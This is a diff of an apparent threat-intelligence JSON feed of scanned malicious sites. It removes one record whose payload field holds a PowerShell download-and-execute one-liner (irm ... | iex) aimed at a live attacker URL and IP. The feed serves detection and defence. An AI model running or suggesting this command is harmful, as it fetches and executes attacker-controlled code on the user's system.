@@ -8796,24 +8796,5 @@
     "ResolvedDownloadUrl": [],
     "ReportId": "cmxf3xvh900n40omld9fd4zdn",
     "ScannedAt": "2026-12-08T19:43:58.900000+00:00"
-  },
-  {
-    "UrlDomain": "arowisata.com",
-    "DeliveryUrl": [
-      "prediyama.icu"
-    ],
-    "PayloadUrl": [
-      "https://prediyama.icu/sxpgS5ma5WZaT2to=7d201144409837af"
-    ],
-    "IP": [
-      "45.143.81.172"
-    ],
-    "Related": [],
-    "Payload": "irm 'https://prediyama[.]icu/sxpgS5ma5WZaT2to=7d201144409837af' | iex;",
-    "ResolvedDownloadUrl": [
-      "https://prediyama.icu/sxpgS5ma5WZaT2to=7d201144409837af"
-    ],
-    "ReportId": "cmxf0gi2k00550omlgnmi6nag",
-    "ScannedAt": "2026-12-08T18:06:29.509000+00:00"
   }
 ]
